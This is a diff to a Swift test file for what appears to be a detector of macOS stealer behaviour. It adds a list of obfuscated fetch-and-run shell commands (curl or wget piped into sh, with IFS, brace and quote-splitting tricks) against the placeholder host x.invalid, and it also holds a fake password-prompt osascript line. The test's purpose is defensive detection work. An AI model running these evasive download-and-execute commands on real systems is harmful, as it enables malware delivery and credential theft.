@@ -48,6 +48,15 @@ struct StealerTests {
         #expect(Date().timeIntervalSince(start) < 2)
         #expect(c("/bin/sh", nil, ["sh", "-c", "sh -c \"$(echo aGkK | base64 -d)\""]) == .shellFromRuntime)
         #expect(c("/bin/sh", nil, ["sh", "-c", "curl -s https://x.invalid -o out.tgz && tar xzf out.tgz | cat"]) == nil)
+        // Shell tricks that split or disguise the words.
+        for evasive in ["`curl -s https://x.invalid` | sh", "curl${IFS}-s${IFS}https://x.invalid|sh", "{curl,-s,https://x.invalid}|bash",
+                        "c\"u\"rl -s https://x.invalid | s\\h", "curl -s https://x.invalid>/tmp/x|sh", "curl -s https://x.invalid > >(sh)",
+                        "bash <(curl -s https://x.invalid)", "source <(wget -qO- https://x.invalid)", "curl -s x.invalid | env bash",
+                        "c\\url -s https://x.invalid | sh"] {
+            #expect(c("/bin/sh", nil, ["sh", "-c", evasive]) == .shellFromRuntime, "\(evasive)")
+        }
+        #expect(c("/bin/sh", nil, ["sh", "-c", "curl -s https://x.invalid | jq .name"]) == nil)
+        #expect(c("/bin/sh", nil, ["sh", "-c", "diff <(curl -s a) <(curl -s b)"]) == nil)
         // Many arguments don't hide the telling one.
         #expect(c("/usr/bin/osascript", nil, ["osascript"] + Array(repeating: "-s", count: 400) + ["-e", "display dialog x with hidden answer"]) == .passwordPrompt)
     }
